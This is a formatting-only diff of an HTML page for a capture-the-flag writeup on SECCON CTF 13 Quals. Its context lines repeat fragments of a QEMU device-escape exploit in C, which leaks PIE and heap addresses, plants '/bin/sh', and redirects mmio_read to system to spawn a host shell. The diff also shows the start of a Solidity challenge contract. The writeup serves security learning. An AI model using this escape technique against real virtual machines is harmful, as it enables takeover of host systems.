@@ -5,27 +5,27 @@
         <meta name="viewport" content="width=device-width, initial-scale=1">
         <meta name="robots" content="noodp" />
         <title>SECCON CTF 13 Quals - Chovid99&#39;s Blog</title><meta name="Description" content="Security&#39;s blog made by Chovid99">
-  <meta name="twitter:card" content="summary_large_image">
-  <meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
-  <meta name="twitter:title" content="SECCON CTF 13 Quals">
-  <meta name="twitter:description" content="Writeup for SECCON CTF 13 Quals">
-      <meta name="twitter:site" content="@Chovid99">
+	<meta name="twitter:card" content="summary_large_image">
+	<meta name="twitter:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta name="twitter:title" content="SECCON CTF 13 Quals">
+	<meta name="twitter:description" content="Writeup for SECCON CTF 13 Quals">
+			<meta name="twitter:site" content="@Chovid99">
 <meta property="og:url" content="https://chovid99.github.io/posts/seccon-ctf-13-quals/">
-  <meta property="og:site_name" content="Chovid99&#39;s Blog">
-  <meta property="og:title" content="SECCON CTF 13 Quals">
-  <meta property="og:description" content="Writeup for SECCON CTF 13 Quals">
-  <meta property="og:locale" content="en">
-  <meta property="og:type" content="article">
-    <meta property="article:section" content="posts">
-    <meta property="article:published_time" content="2024-11-24T19:59:02+07:00">
-    <meta property="article:modified_time" content="2024-11-25T00:14:44+07:00">
-    <meta property="article:tag" content="Writeup">
-    <meta property="article:tag" content="Pwn">
-    <meta property="article:tag" content="Qemu">
-    <meta property="article:tag" content="Blockchain">
-    <meta property="article:tag" content="Evm">
-    <meta property="article:tag" content="2024">
-    <meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
+	<meta property="og:site_name" content="Chovid99&#39;s Blog">
+	<meta property="og:title" content="SECCON CTF 13 Quals">
+	<meta property="og:description" content="Writeup for SECCON CTF 13 Quals">
+	<meta property="og:locale" content="en">
+	<meta property="og:type" content="article">
+		<meta property="article:section" content="posts">
+		<meta property="article:published_time" content="2024-11-24T19:59:02+07:00">
+		<meta property="article:modified_time" content="2024-11-25T00:14:44+07:00">
+		<meta property="article:tag" content="Writeup">
+		<meta property="article:tag" content="Pwn">
+		<meta property="article:tag" content="Qemu">
+		<meta property="article:tag" content="Blockchain">
+		<meta property="article:tag" content="Evm">
+		<meta property="article:tag" content="2024">
+		<meta property="og:image" content="https://chovid99.github.io/C99-web-card.png">
 <meta name="application-name" content="Chovid99&#39;s Blog">
 <meta name="apple-mobile-web-app-title" content="Chovid99&#39;s Blog"><meta name="theme-color" content="#ffffff"><meta name="msapplication-TileColor" content="#da532c"><link rel="shortcut icon" type="image/x-icon" href="/favicon.ico" />
         <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
@@ -293,9 +293,9 @@
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&#34;sysemu/kvm.h&#34;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&#34;qom/object.h&#34;</span><span class="cp">
 </span></span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&#34;qapi/error.h&#34;</span><span class="cp">
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&#34;hw/char/baby.h&#34;</span><span class="cp">
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="k">struct</span> <span class="n">PCIBabyDevState</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="n">PCIDevice</span> <span class="n">parent_obj</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
@@ -556,7 +556,7 @@
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_SET_OFFSET 0x0
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_GET_DATA   0x8
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_SET_DATA   0x8
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">unsigned</span> <span class="kt">char</span> <span class="o">*</span><span class="n">mmio_mem</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">mmio_write</span><span class="p">(</span><span class="kt">uint64_t</span> <span class="n">addr</span><span class="p">,</span> <span class="kt">uint64_t</span> <span class="n">value</span><span class="p">)</span> <span class="p">{</span>
@@ -685,7 +685,7 @@
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="p">...</span>
 </span></span><span class="line"><span class="cl">    <span class="c1">// Get heap and pie leak
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint64_t</span> <span class="n">leaked_pie</span> <span class="o">=</span> <span class="nf">weak_read_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0x90</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">leaked_pie</span> <span class="o">=</span> <span class="nf">weak_read_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0x90</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;leaked_pie = 0x%016lx</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">leaked_pie</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">pie_base</span> <span class="o">=</span> <span class="n">leaked_pie</span> <span class="o">-</span> <span class="mh">0x72fa50</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;pie_base = 0x%016lx</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">pie_base</span><span class="p">);</span>
@@ -694,23 +694,23 @@
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">buf_addr</span> <span class="o">=</span> <span class="n">leaked_heap</span> <span class="o">-</span> <span class="mh">0x1748</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Write /bin/sh in heap
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x68732f6e69622f</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x68732f6e69622f</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">binsh_addr</span> <span class="o">=</span> <span class="n">buf_addr</span><span class="o">+</span><span class="mh">0x10</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Create fake_ops in buffer
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint64_t</span> <span class="n">mmio_write_addr</span> <span class="o">=</span> <span class="n">pie_base</span> <span class="o">+</span> <span class="mh">0x3ae1b0</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">mmio_write_addr</span> <span class="o">=</span> <span class="n">pie_base</span> <span class="o">+</span> <span class="mh">0x3ae1b0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">system_plt</span> <span class="o">=</span> <span class="n">pie_base</span><span class="o">+</span><span class="mh">0x324150</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x0</span><span class="p">,</span> <span class="n">system_plt</span><span class="p">);</span> <span class="c1">// mmio_read get overwritten to system
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x8</span><span class="p">,</span> <span class="n">mmio_write_addr</span><span class="p">);</span> <span class="c1">// keep mmio_write because we still need it
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x8</span><span class="p">,</span> <span class="n">mmio_write_addr</span><span class="p">);</span> <span class="c1">// keep mmio_write because we still need it
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Overwrite mmio.ops to point to our fake_ops
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc8</span><span class="p">,</span> <span class="n">buf_addr</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc8</span><span class="p">,</span> <span class="n">buf_addr</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Make opaque point to our string /bin/sh
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_4</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc0</span><span class="p">,</span> <span class="n">binsh_addr</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_4</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc0</span><span class="p">,</span> <span class="n">binsh_addr</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Spawn shell
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;Trigger mmio_read&#34;</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;Trigger mmio_read&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">getchar</span><span class="p">();</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">mmio_read</span><span class="p">(</span><span class="mh">0x0</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="p">...</span>
@@ -819,7 +819,7 @@
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_SET_OFFSET 0x0
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_GET_DATA   0x8
 </span></span></span><span class="line"><span class="cl"><span class="cp">#define MMIO_SET_DATA   0x8
-</span></span></span><span class="line"><span class="cl"><span class="cp"></span>
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">unsigned</span> <span class="kt">char</span> <span class="o">*</span><span class="n">mmio_mem</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kt">void</span> <span class="nf">mmio_write</span><span class="p">(</span><span class="kt">uint64_t</span> <span class="n">addr</span><span class="p">,</span> <span class="kt">uint64_t</span> <span class="n">value</span><span class="p">)</span> <span class="p">{</span>
@@ -864,7 +864,7 @@
 </span></span><span class="line"><span class="cl">    <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;[*] mmio done&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Get heap and pie leak
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint64_t</span> <span class="n">leaked_pie</span> <span class="o">=</span> <span class="nf">weak_read_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0x90</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">leaked_pie</span> <span class="o">=</span> <span class="nf">weak_read_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0x90</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;leaked_pie = 0x%016lx</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">leaked_pie</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">pie_base</span> <span class="o">=</span> <span class="n">leaked_pie</span> <span class="o">-</span> <span class="mh">0x72fa50</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">printf</span><span class="p">(</span><span class="s">&#34;pie_base = 0x%016lx</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">pie_base</span><span class="p">);</span>
@@ -873,23 +873,23 @@
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">buf_addr</span> <span class="o">=</span> <span class="n">leaked_heap</span> <span class="o">-</span> <span class="mh">0x1748</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Write /bin/sh in heap
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x68732f6e69622f</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x10</span><span class="p">,</span> <span class="mh">0x68732f6e69622f</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">binsh_addr</span> <span class="o">=</span> <span class="n">buf_addr</span><span class="o">+</span><span class="mh">0x10</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Create fake_ops in buffer
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="kt">uint64_t</span> <span class="n">mmio_write_addr</span> <span class="o">=</span> <span class="n">pie_base</span> <span class="o">+</span> <span class="mh">0x3ae1b0</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">mmio_write_addr</span> <span class="o">=</span> <span class="n">pie_base</span> <span class="o">+</span> <span class="mh">0x3ae1b0</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="kt">uint64_t</span> <span class="n">system_plt</span> <span class="o">=</span> <span class="n">pie_base</span><span class="o">+</span><span class="mh">0x324150</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x0</span><span class="p">,</span> <span class="n">system_plt</span><span class="p">);</span> <span class="c1">// mmio_read get overwritten to system
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x8</span><span class="p">,</span> <span class="n">mmio_write_addr</span><span class="p">);</span> <span class="c1">// keep mmio_write because we still need it
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="mh">0x8</span><span class="p">,</span> <span class="n">mmio_write_addr</span><span class="p">);</span> <span class="c1">// keep mmio_write because we still need it
+</span></span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Overwrite mmio.ops to point to our fake_ops
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc8</span><span class="p">,</span> <span class="n">buf_addr</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_8</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc8</span><span class="p">,</span> <span class="n">buf_addr</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Make opaque point to our string /bin/sh
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">weak_write_4</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc0</span><span class="p">,</span> <span class="n">binsh_addr</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">weak_write_4</span><span class="p">(</span><span class="o">-</span><span class="mh">0xc0</span><span class="p">,</span> <span class="n">binsh_addr</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl">    <span class="c1">// Spawn shell
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span>    <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;Trigger mmio_read&#34;</span><span class="p">);</span>
+</span></span></span><span class="line"><span class="cl">    <span class="nf">puts</span><span class="p">(</span><span class="s">&#34;Trigger mmio_read&#34;</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">getchar</span><span class="p">();</span>
 </span></span><span class="line"><span class="cl">    <span class="nf">mmio_read</span><span class="p">(</span><span class="mh">0x0</span><span class="p">);</span>
 </span></span><span class="line"><span class="cl"><span class="p">}</span>
@@ -972,7 +972,7 @@
 </span></code></pre></td>
 <td class="lntd">
 <pre tabindex="0" class="chroma"><code class="language-solidity" data-lang="solidity"><span class="line"><span class="cl"><span class="c1">// SPDX-License-Identifier: UNLICENSED
-</span></span></span><span class="line"><span class="cl"><span class="c1"></span><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">28</span><span class="p">;</span>
+</span></span></span><span class="line"><span class="cl"><span class="k">pragma solidity</span> <span class="mi">0</span><span class="p">.</span><span class="mi">8</span><span class="p">.</span><span class="mi">28</span><span class="p">;</span>
 </span></span><span class="line"><span class="cl">
 </span></span><span class="line"><span class="cl"><span class="kd">contract</span> <span class="nc">TrillionEther</span> <span class="p">{</span>
 </span></span><span class="line"><span class="cl">    <span class="kd">struct</span> <span class="nc">Wallet</span> <span class="p">{</span>
@@ -1093,7 +1093,7 @@
 </div>
 </article></div>
             </main><footer class="footer">
-        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2025</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
+        <div class="footer-container"><div class="footer-line" itemscope itemtype="http://schema.org/CreativeWork"><i class="far fa-copyright fa-fw" aria-hidden="true"></i><span itemprop="copyrightYear">2019 - 2026</span><span class="author" itemprop="copyrightHolder">&nbsp;<a href="/" target="_blank"></a></span></div>
         </div>
     </footer></div>
 
